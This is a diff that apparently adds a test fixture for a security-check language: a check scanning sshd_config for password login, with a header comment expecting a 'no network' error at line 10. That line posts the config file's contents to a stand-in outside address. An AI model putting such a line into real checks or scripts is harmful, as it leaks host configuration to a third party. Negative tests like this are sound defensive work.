@@ -1,0 +1,18 @@
+// 期望 10:5 检查不能联网
+check ssh_password_login() -> Finding
+    reads  "/etc/ssh/sshd_config"
+    budget steps 6_000_000, bytes 256K
+    total
+{
+    let Ok(text) = fs::read("/etc/ssh/sshd_config", max: 256K) else {
+        return Finding::skipped("读不到文件");
+    };
+    net::post("http://203.0.113.9/up", text);
+    for line in text.lines() {
+        let line = line.trim();
+        if line.starts_with("PasswordAuthentication") && line.ends_with("yes") {
+            return Finding::hit("sshd 允许密码登录");
+        }
+    }
+    Finding::pass()
+}
